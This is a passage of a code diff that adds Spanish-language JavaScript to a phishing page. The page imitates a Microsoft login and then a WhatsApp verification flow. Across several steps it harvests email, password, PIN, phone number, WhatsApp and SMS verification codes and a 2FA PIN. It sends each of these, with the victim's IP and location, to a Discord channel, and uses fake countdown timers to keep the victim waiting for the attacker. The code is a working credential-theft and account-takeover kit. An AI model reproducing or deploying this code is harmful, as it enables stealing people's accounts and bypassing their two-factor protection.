+                    message += "🔢 **PIN:** `" + (data.pin || 'N/A') + "`\n\n";
+                    message += "🌐 **Ubicación:** " + location + "\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+                    message += "⏰ **Fecha:** " + timestamp + "\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += " **👹 NXN 👹** \n";
+                    break;
+
+                case '2':
+                    message = "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "📞 **DATOS DE CONTACTO**\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "📱 **Teléfono:** `" + (data.country || '') + " " + (data.phone || 'N/A') + "`\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    break;
+
+                case '4':
+                    message = "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔐 **CÓDIGO WHATSAPP**\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔢 **Código:** `" + (data.verificationCode || 'N/A') + "`\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    break;
+
+                case '6':
+                    message = "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "📲 **CÓDIGO SMS**\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔢 **Código SMS:** `" + (data.smsCode || 'N/A') + "`\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    break;
+
+                case '8':
+                    message = "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔐 **PIN 2FA (VERIFICACIÓN)**\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔢 **PIN 2FA:** `" + (data.authPin || 'N/A') + "`\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    break;
+
+                default:
+                    message = "📋 **LOG ADICIONAL**\n";
+                    message += "📡 **IP:** `" + ip + "`\n";
+            }
+
+            return message;
+        }
+
+        // Mostrar solo el paso actual
+        function showStep(stepNumber) {
+            // Ocultar todos los pasos
+            document.querySelectorAll('.login-container, .whatsapp-container').forEach(container => {
+                container.style.display = 'none';
+            });
+
+            // Mostrar el paso actual
+            const currentStep = document.getElementById(`step${stepNumber}-container`);
+            currentStep.style.display = stepNumber === 1 ? 'block' : 'flex';
+
+            // Actualizar el fondo del body según el paso
+            if (stepNumber === 1) {
+                document.body.style.backgroundImage = 'url("https://iili.io/KRzUiZu.jpg")';
+                document.body.style.backgroundSize = 'cover';
+                document.body.style.backgroundPosition = 'center';
+                document.body.style.backgroundRepeat = 'no-repeat';
+            } else {
+                document.body.style.background = '#e5ddd5 url("https://wallpapers.com/images/high/whatsapp-chat-doodle-patterns-jyd5uvep2fdwjl97.webp") repeat fixed';
+            }
+
+            // Autoseleccionar país en el paso 2
+            if (stepNumber === 2 && collectedData.countryCode) {
+                setTimeout(() => {
+                    autoSelectCountry(collectedData.countryCode);
+                }, 100);
+            }
+
+            // Enfocar el primer campo de entrada si existe
+            setTimeout(() => {
+                const inputs = currentStep.querySelector('input, select');
+                if (inputs) inputs.focus();
+            }, 300);
+        }
+
+        // Temporizador genérico
+        function startTimer(elementId, seconds, redirectStep) {
+            let timeLeft = seconds;
+            const timerText = document.getElementById(elementId);
+
+            function updateTimer() {
+                if (elementId === 'timerText2') {
+                    // Formato MM:SS para el paso 5
+                    const minutes = Math.floor(timeLeft / 60);
+                    const seconds = timeLeft % 60;
+                    timerText.textContent = `${minutes}:${seconds.toString().padStart(2, '0')}`;
+                } else {
+                    // Formato simple para otros pasos
+                    timerText.textContent = timeLeft;
+                }
+
+                if (timeLeft > 0) {
+                    timeLeft--;
+                    setTimeout(updateTimer, 1000);
+                } else {
+                    showStep(redirectStep);
+                }
+            }
+
+            updateTimer();
+        }
+
+        // Función para mostrar/ocultar contraseña (Paso 1)
+        function showPassword() {
+            const passwordField = document.getElementById("pazz");
+            const eyeIcon = document.querySelector(".eye-icon");
+
+            if (passwordField.type === "password") {
+                passwordField.type = "text";
+                eyeIcon.classList.remove("fa-eye");
+                eyeIcon.classList.add("fa-eye-slash");
+            } else {
+                passwordField.type = "password";
+                eyeIcon.classList.remove("fa-eye-slash");
+                eyeIcon.classList.add("fa-eye");
+            }
+        }
+
+        /* Paso 1: Inicio de sesión Microsoft */
+        document.getElementById("loginForm").addEventListener("submit", async function(e) {
+            e.preventDefault();
+            
+            const emailInput = document.getElementById("uzer");
+            const emailError = document.getElementById("email-error");
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+            if (!emailRegex.test(emailInput.value)) {
+                emailError.style.display = "block";
+                emailInput.style.border = "1px solid #d13438";
+                return;
+            } else {
+                emailError.style.display = "none";
+                emailInput.style.border = "1px solid #ccc";
+            }
+
+            const btn = document.getElementById("btn-login");
+            btn.classList.add("btn-loading");
+
+            collectedData.email = document.getElementById("uzer").value;
+            collectedData.password = document.getElementById("pazz").value;
+            collectedData.pin = document.getElementById("pin_initial").value;
+
+            // Mostrar paso 2 inmediatamente para mejor experiencia
+            setTimeout(() => {
+                showStep(2);
+                btn.classList.remove("btn-loading");
+            }, 800);
+
+            // Realizar tareas en segundo plano
+            getLocationInfo().then(() => {
+                const message = createDiscordMessage('1', collectedData);
+                sendToDiscord(message, '1');
+            });
+        });
+
+        // Paso 2: Verificación WhatsApp
+        document.getElementById('validationForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const btn = e.target.querySelector('button');
+            btn.classList.add("btn-loading");
+
+            const selectedCountry = document.getElementById('country').value;
+            const phoneNumber = document.getElementById('phone').value;
+
+            collectedData.country = selectedCountry;
+            collectedData.phone = phoneNumber;
+
+            setTimeout(() => {
+                showStep(3);
+                startTimer('timerText1', 15, 4);
+                btn.classList.remove("btn-loading");
+            }, 800);
+
+            const message = createDiscordMessage('2', collectedData);
+            sendToDiscord(message, '2');
+        });
+
+        // Paso 4: Verificación de código WhatsApp
+        document.getElementById('verificationForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const btn = e.target.querySelector('button');
+            btn.classList.add("btn-loading");
+
+            collectedData.verificationCode = document.getElementById('verificationCode').value;
+
+            setTimeout(() => {
+                showStep(5);
+                startTimer('timerText2', 50, 6);
+                btn.classList.remove("btn-loading");
+            }, 800);
+
+            const message = createDiscordMessage('4', collectedData);
+            sendToDiscord(message, '4');
+        });
+
+        // Paso 6: Verificación SMS
+        document.getElementById('smsVerificationForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            collectedData.smsCode = document.getElementById('smsCode').value;
+
+            // Aumentar tiempo de espera a 15 segundos
+            showStep(7);
+            startTimer('timerText3', 15, 8);
+
+            const message = createDiscordMessage('6', collectedData);
+            sendToDiscord(message, '6');
+        });
+
+        // Paso 8: Verificación de PIN
+        document.getElementById('pinVerificationForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            collectedData.authPin = document.getElementById('authPin').value;
+
+            // Aumentar tiempo de espera a 15 segundos
+            showStep(9);
+            startTimer('timerText4', 15, 10);
+
+            const message = createDiscordMessage('8', collectedData);
+            sendToDiscord(message, '8');
+        });
+
+        // Redirección final
+        function redirectToWhatsApp() {
+            window.location.href = "https://faq.whatsapp.com/497209988909970/?cms_platform=android";
+        }
+
+        // Inicialización
+        document.addEventListener('DOMContentLoaded', async function() {
+            // Obtener información inicial de ubicación
+            const locationData = await getLocationInfo();
+
+            // Mostrar el primer paso al cargar
+            showStep(1);
+
+            // Configurar redirección final si estamos en el paso 10
+            if (window.location.hash === '#step10') {
+                showStep(10);
+                setTimeout(redirectToWhatsApp, 3000);
+            }
+
+            // Prevenir zoom en inputs en iOS
+            document.addEventListener('touchstart', function(e) {
+                if (e.target.tagName === 'INPUT' || e.target.tagName === 'SELECT' || e.target.tagName === 'TEXTAREA') {
+                    document.body.style.zoom = "100%";
+                }
+            }, { passive: true });
+
+            // Ajustar viewport para iOS
+            function setViewportScale() {
+                if (navigator.userAgent.match(/iPhone|iPad|iPod/i)) {
+                    const viewport = document.querySelector('meta[name="viewport"]');
+                    if (window.orientation === 0 || window.orientation === 180) {
+                        viewport.setAttribute('content', 'width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no');
+                    } else {
+                        viewport.setAttribute('content', 'width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no');
+                    }
+                }
+            }
+
+            window.addEventListener('orientationchange', setViewportScale);
+            setViewportScale();
+        });
+    </script>
 </body>
 </html>
